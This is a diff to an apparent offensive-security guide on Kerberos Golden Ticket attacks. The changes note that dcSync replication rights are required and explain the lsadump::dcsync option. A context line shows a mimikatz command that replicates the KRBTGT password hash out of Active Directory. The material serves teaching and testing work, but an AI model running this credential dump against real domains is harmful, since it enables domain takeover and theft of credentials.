@@ -17,7 +17,7 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 * FQDN of the domain
 * SID of the domain
 * KRBTGT password hash
-* existing Username 
+* existing Username with replication permissions (dcSync)
 
 ![AttackFlow](https://en.hackndo.com/assets/uploads/2019/02/goldenticket.png)
 
@@ -28,7 +28,7 @@ Importantly, before sending a TGT, the KDC encrypts it using the password hash f
 `mimikatz.exe "lsadump::dcsync /domain:mydomain.com /user:mydomain.com\KRBTGT"`
 
 **Options:**  
-/lsadump::dcsync -   
+/lsadump::dcsync - replicate credentials from Active Directory with a user session that have dcSync rights
 /domain — The FQDN of the domain  
 /user — The KRBTGT user  
 
